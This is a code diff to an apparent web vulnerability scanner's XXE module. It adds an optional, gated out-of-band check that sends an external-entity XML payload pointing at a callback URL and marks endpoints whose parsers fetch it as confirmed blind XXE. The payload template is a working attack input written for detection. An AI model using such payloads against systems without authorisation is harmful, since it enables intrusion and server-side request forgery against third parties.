@@ -32,6 +32,7 @@ from loguru import logger
 
 from scanner.engine import Finding, Severity, ScanEngine
 from scanner.evidence import from_response, note
+from scanner.oob.oob_confirm import OOBConfirmer, oob_confirmation_enabled
 from scanner.vulns._common import is_safe_mode
 
 MODULE = "xxe_detect"
@@ -240,6 +241,87 @@ def _error_is_generic(engine: ScanEngine, url: str) -> bool:
     return bresp is not None and _ERROR_RE.search(bresp.text) is not None
 
 
+def _oob_doc(url: str) -> str:
+    """An external-entity document that makes the parser fetch *url* (blind-XXE callback)."""
+    return (f'<?xml version="1.0" encoding="UTF-8"?>'
+            f'<!DOCTYPE hades [<!ENTITY xxe SYSTEM "{url}">]>'
+            f'<hades>&xxe;</hades>')
+
+
+def _oob_blind_finding(url: str, hit, doc: str, callback: str) -> Finding:
+    """A fresh HIGH, OOB-verified finding for a blind XXE (no reflection, no error)."""
+    f = _finding(
+        url, f"XXE: blind, confirmed out-of-band at {urlparse(url).path or '/'}",
+        (f"The endpoint parsed an external entity pointing at a unique Hades callback URL and the "
+         f"server made an outbound request to it (HTTP {hit.method} from {hit.source_ip}). This proves "
+         "XML External Entity processing is enabled and reaches attacker-controlled hosts even though "
+         "nothing is reflected in the response (blind XXE) — file disclosure and SSRF-via-XML are "
+         "likely possible."),
+        Severity.HIGH, doc, None, f"out-of-band callback from {hit.source_ip}",
+        verified=True,
+        verification=f"out-of-band callback received from {hit.source_ip} ({hit.method})",
+        confidence="high")
+    f.raw["oob_confirmed"] = True
+    f.raw["source_ip"] = hit.source_ip
+    f.raw["oob_proof_url"] = callback
+    f.raw["evidence"].append(f"server called back from {hit.source_ip} ({hit.method}) on {callback}")
+    return f
+
+
+def _upgrade_with_oob(finding: Finding, hit, callback: str) -> None:
+    """Promote an in-band XXE finding to HIGH, now backed by an out-of-band callback."""
+    finding.severity = Severity.HIGH
+    finding.verified = True
+    finding.verification = (f"out-of-band callback from {hit.source_ip} ({hit.method}) — "
+                            "the parser really resolves external entities to remote hosts")
+    finding.raw["verified"] = True
+    finding.raw["verification"] = finding.verification
+    finding.raw["oob_confirmed"] = True
+    finding.raw["source_ip"] = hit.source_ip
+    finding.raw["oob_proof_url"] = callback
+    finding.raw.setdefault("evidence", []).append(
+        f"out-of-band: server called back from {hit.source_ip} ({hit.method}) on {callback}")
+
+
+def _confirm_oob(engine: ScanEngine, endpoints: list[str],
+                 findings: list[Finding]) -> list[Finding]:
+    """Gated (--exploit + --oob-host) OOB pass: POST an external-entity doc pointing at a unique
+    callback URL to each endpoint, wait once, and mark proven any endpoint the parser fetched from.
+    Upgrades a matching in-band finding or adds a blind-XXE one. A no-op when the gate is not met."""
+    if not oob_confirmation_enabled(engine):
+        return findings
+
+    by_loc = {f.raw.get("location"): f for f in findings}
+    with OOBConfirmer(engine) as oob:
+        if not oob.enabled:
+            return findings
+        pending: list[tuple[str, str, str, str]] = []   # (token, callback, url, doc)
+        for url in endpoints:
+            token, callback = oob.mint()
+            doc = _oob_doc(callback)
+            _post_xml(engine, url, doc)
+            pending.append((token, callback, url, doc))
+
+        oob.wait()
+
+        confirmed = 0
+        for token, callback, url, doc in pending:
+            hit = oob.hit(token)
+            if hit is None:
+                continue
+            confirmed += 1
+            existing = by_loc.get(url)
+            if existing is not None:
+                _upgrade_with_oob(existing, hit, callback)
+            else:
+                new = _oob_blind_finding(url, hit, doc, callback)
+                findings.append(new)
+                by_loc[url] = new
+    if confirmed:
+        logger.info(f"xxe_detect: {confirmed} XXE finding(s) proven out-of-band")
+    return findings
+
+
 def run(engine: ScanEngine) -> list[Finding]:
     if is_safe_mode(engine):
         return [Finding(MODULE, "XXE Scan Skipped (Safe Mode)",
@@ -260,6 +342,9 @@ def run(engine: ScanEngine) -> list[Finding]:
             result = fut.result()
             if result:
                 findings.append(result)
+
+    # Optional out-of-band confirmation (authorised, gated): upgrade to proof / catch blind XXE.
+    findings = _confirm_oob(engine, endpoints, findings)
 
     if not findings:
         return [Finding(MODULE, "XXE: None Detected (in-band)",
